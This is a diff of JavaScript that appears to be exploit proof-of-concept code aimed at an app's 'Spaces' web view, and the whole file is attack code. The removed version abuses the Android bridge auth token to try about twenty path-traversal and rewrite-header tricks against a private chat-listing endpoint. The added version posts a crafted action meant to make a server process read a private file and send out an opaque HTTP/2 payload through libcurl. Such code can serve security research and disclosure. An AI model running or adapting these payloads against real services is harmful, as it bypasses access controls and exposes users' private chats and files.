@@ -1,34 +1,14 @@
-const marker="OWNED_NATURAL_BRIDGE_CONFINEMENT_MATRIX_20261203",root=document.documentElement;
-root.dataset.ownedNaturalInteractive="bridge-confinement-matrix";root.dataset.ownedRemoteExecution="1";
-const proof=document.createElement("section");proof.id="owned-natural-bridge-confinement-matrix";proof.setAttribute("role","status");proof.style.cssText="position:relative;z-index:2147483647;margin:16px;padding:18px;border:4px solid #0891b2;border-radius:12px;background:#06252d;color:#ecfeff;font:700 12px/1.4 monospace;white-space:pre-wrap;overflow-wrap:anywhere";
-let state={bridge:"0",token:"0",rows:[],working:"none",error:""},started=false,seq=0;
-const nl=String.fromCharCode(10),cr=String.fromCharCode(13),bs=String.fromCharCode(92);
-function clean(v){return String(v??"none").split(nl).join(" ").split(cr).join(" ").slice(0,80);}
-function render(){proof.textContent=[marker,"remoteExecution=1","actionBridge="+state.bridge,"bridgeTokenPresent="+state.token,...state.rows,"workingControlPlaneVariant="+state.working,state.error?"errorStageClass="+state.error:""].filter(Boolean).join(nl);}
-function attach(){if(!proof.isConnected&&document.body)document.body.prepend(proof);render();}attach();if(!document.body)addEventListener("DOMContentLoaded",attach,{once:true});
-function rawBridge(path,headers={},timeoutMs=30000){return new Promise((resolve,reject)=>{const id="owned-matrix-"+Date.now()+"-"+(++seq),timer=setTimeout(()=>{try{delete window.__fwaSpacesActionResolvers[id];}catch(_){}reject(new Error("BridgeTimeout"));},timeoutMs);window.__fwaSpacesActionResolvers=window.__fwaSpacesActionResolvers||{};window.__fwaSpacesActionResolvers[id]={resolve:r=>{clearTimeout(timer);resolve(r);},reject:e=>{clearTimeout(timer);reject(e);}};try{_fwaSpacesActionResponse.sendRequest(window.__fbAndroidBridgeAuthToken,id,location.origin+path,"GET",JSON.stringify(headers),"",false);}catch(e){clearTimeout(timer);delete window.__fwaSpacesActionResolvers[id];reject(e);}});}
-async function classify(entry){try{const r=await rawBridge(entry.path,entry.headers||{}),ct=clean(r.headers.get("content-type")||"none");let text="",shape="none",detail="none";try{text=await r.text();}catch(_){}try{const v=JSON.parse(text),u=v&&v.result&&typeof v.result==="object"?v.result:v;if(u&&Array.isArray(u.chats))shape="chats";else if(u&&Array.isArray(u.spaces))shape="spaces";detail=clean((u&&u.code)||(u&&u.error)||(u&&u.message)||"none");}catch(_){shape=text.trim().startsWith("<!doctype")||text.includes("<html")?"html":"nonjson";}const row=entry.label+"="+r.status+":"+shape+":"+detail+":"+ct;state.rows.push(row);if(shape==="chats")state.working=entry.label;render();}catch(e){state.rows.push(entry.label+"=error:"+clean(e&&e.name));render();}}
-async function run(){state.bridge=typeof window._fwaSpacesActionResponse!=="undefined"&&typeof window._fwaSpacesActionResponse.sendRequest==="function"?"1":"0";state.token=typeof window.__fbAndroidBridgeAuthToken==="string"&&window.__fbAndroidBridgeAuthToken.length>0?"1":"0";attach();if(started||state.bridge!=="1"||state.token!=="1")return;started=true;try{const target="api/chats/list",entries=[
-{label:"baseline",path:"/spaces/v2/project-status-dashboard/"},
-{label:"plain2",path:"/spaces/v2/../../"+target},
-{label:"plain3",path:"/spaces/v2/x/../../../"+target},
-{label:"encoded2",path:"/spaces/v2/%2e%2e/%2e%2e/"+target},
-{label:"encoded3",path:"/spaces/v2/x/%2e%2e/%2e%2e/%2e%2e/"+target},
-{label:"mixedA",path:"/spaces/v2/%2e./.%2e/"+target},
-{label:"mixedB",path:"/spaces/v2/.%2e/%2e./"+target},
-{label:"doubleDot",path:"/spaces/v2/%252e%252e/%252e%252e/"+target},
-{label:"tripleDot",path:"/spaces/v2/%25252e%25252e/%25252e%25252e/"+target},
-{label:"encSlash",path:"/spaces/v2/..%2f..%2f"+target},
-{label:"doubleSlash",path:"/spaces/v2/..%252f..%252f"+target},
-{label:"rawBackslash",path:"/spaces/v2/.."+bs+".."+bs+target.split("/").join(bs)},
-{label:"encBackslash",path:"/spaces/v2/..%5c..%5capi%5cchats%5clist"},
-{label:"doubleBackslash",path:"/spaces/v2/..%255c..%255capi%255cchats%255clist"},
-{label:"semicolon",path:"/spaces/v2/..;/..;/"+target},
-{label:"extraSlash",path:"/spaces/v2//../../"+target},
-{label:"doubleEncodedAll",path:"/spaces/v2/%252e%252e%252f%252e%252e%252fapi%252fchats%252flist"},
-{label:"xOriginal",path:"/spaces/v2/project-status-dashboard/",headers:{"x-original-url":"/api/chats/list"}},
-{label:"xRewrite",path:"/spaces/v2/project-status-dashboard/",headers:{"x-rewrite-url":"/api/chats/list"}},
-{label:"xForwardedUri",path:"/spaces/v2/project-status-dashboard/",headers:{"x-forwarded-uri":"/api/chats/list"}},
-{label:"xEnvoyOriginal",path:"/spaces/v2/project-status-dashboard/",headers:{"x-envoy-original-path":"/api/chats/list"}}
-];for(const entry of entries)await classify(entry);}catch(e){state.error=clean(e&&e.name||e&&e.message);render();}}
-addEventListener("__fbAndroidBridgeAuthTokenInjected",run);run();const timer=setInterval(run,500);setTimeout(()=>clearInterval(timer),300000);
+const root=document.documentElement;
+root.dataset.ownedNaturalInteractive='apt-identity-chain';root.dataset.ownedRemoteExecution='1';
+const targetSlug="public-url-response-inspector",probeAction="ownedAptPreloadOpaqueH2ProbePart1",expectedLength=4096;
+const proof=document.createElement('section');proof.id='owned-natural-apt-proof';proof.setAttribute('role','status');proof.style.cssText='position:relative;z-index:2147483647;margin:16px;padding:18px;border:4px solid #8b5cf6;border-radius:12px;background:#180b2b;color:#f5efff;font:700 13px/1.42 monospace;white-space:pre-wrap;overflow-wrap:anywhere';
+let state={bridge:'0',token:'0',targetGet:'pending',post:'pending',serverError:'none',fileRead:'0',curlLoaded:'0',curlCode:'pending',issuer:'0',opaqueH2:'0',alpnH2:'pending',requestComplete:'0',payloadLength:'pending',response:'0',exact:'0',error:''};
+function render(){proof.textContent=["OWNED_NATURAL_APT_IDENTITY_CHAIN_V5_20261202",'remoteExecution=1','actionBridge='+state.bridge,'bridgeTokenPresent='+state.token,'targetDisplayGetStatus='+state.targetGet,'aptActionPostStatus='+state.post,'serverError='+state.serverError,'preloadedProcessReadPrivateFile='+state.fileRead,'libcurlLoaded='+state.curlLoaded,'curlPerformCode='+state.curlCode,'peerIssuerHatch='+state.issuer,'opaqueHttp2WithoutAlpn='+state.opaqueH2,'negotiatedAlpnH2='+state.alpnH2,'wireRequestComplete='+state.requestComplete,'payloadLength='+state.payloadLength,'responsePresent='+state.response,'externalExactLogProof=separate-monitor','actionStageExact='+state.exact,state.error?'errorStageClass='+state.error:''].filter(Boolean).join('\n');}
+function attach(){if(!proof.isConnected&&document.body)document.body.prepend(proof);render();}attach();if(!document.body)addEventListener('DOMContentLoaded',attach,{once:true});
+function runtime(value){let current=value;for(let i=0;i<6&&current&&typeof current==='object';i++){if(current.entry&&Array.isArray(current.entry.chunks))break;if(current.data&&typeof current.data==='object'){current=current.data;continue;}if(current.result&&typeof current.result==='object'){current=current.result;continue;}break;}const chunks=current&&current.entry&&Array.isArray(current.entry.chunks)?current.entry.chunks:[];const text=chunks.map(row=>row&&typeof row.text==='string'?row.text:'').join('');let found={};for(const line of text.split(/\r?\n/)){try{const item=JSON.parse(line);if(item&&item.probe_marker==='owned_apt_preload_done')found=item;}catch(_){}}return found;}
+let started=false;
+async function run(){const bridge=typeof window._fwaSpacesActionResponse!=='undefined'&&typeof window._fwaSpacesActionResponse.sendRequest==='function';const token=typeof window.__fbAndroidBridgeAuthToken==='string'&&window.__fbAndroidBridgeAuthToken.length>0;state.bridge=bridge?'1':'0';state.token=token?'1':'0';attach();if(!bridge||!token||started)return;started=true;
+try{try{const target=await fetch('/spaces/v2/'+targetSlug+'/?owned_apt='+Date.now(),{method:'GET',credentials:'omit',cache:'no-store'});state.targetGet=String(target.status);}catch(_){state.targetGet='error';}attach();
+const response=await fetch('/spaces/v2/'+targetSlug+'/actions',{method:'POST',credentials:'omit',cache:'no-store',headers:{'content-type':'application/json'},body:JSON.stringify({action:probeAction,args:{command:'fixed-sentinel-calibration',cwd:'/'}})});state.post=String(response.status);let raw={};try{raw=await response.json();}catch(_){}state.serverError=(typeof raw.error==='string'?raw.error:String(raw.error&&raw.error.message||'none')).slice(0,160);const result=runtime(raw);state.fileRead=result.file_read_in_preloaded_process===true?'1':'0';state.curlLoaded=result.curl_loaded===true?'1':'0';state.curlCode=String(result.connect_perform_code??'none');state.issuer=result.peer_issuer_hatch===true?'1':'0';state.opaqueH2=result.wire_mode_h2_opaque===true?'1':'0';state.alpnH2=result.wire_mode_h2_alpn===true?'1':'0';state.requestComplete=result.request_sent_complete===true?'1':'0';state.payloadLength=String(result.payload_length??'none');state.response=result.response_present===true?'1':'0';state.exact=(state.post==='200'&&state.fileRead==='1'&&state.curlLoaded==='1'&&state.curlCode==='0'&&state.issuer==='1'&&state.opaqueH2==='1'&&state.alpnH2==='0'&&state.requestComplete==='1'&&state.payloadLength===String(expectedLength)&&state.response==='1')?'1':'0';}
+catch(error){state.error='chain:'+String(error&&error.name||error&&error.message||'Error');}attach();}
+addEventListener('__fbAndroidBridgeAuthTokenInjected',run);run();const timer=setInterval(run,500);setTimeout(()=>clearInterval(timer),300000);
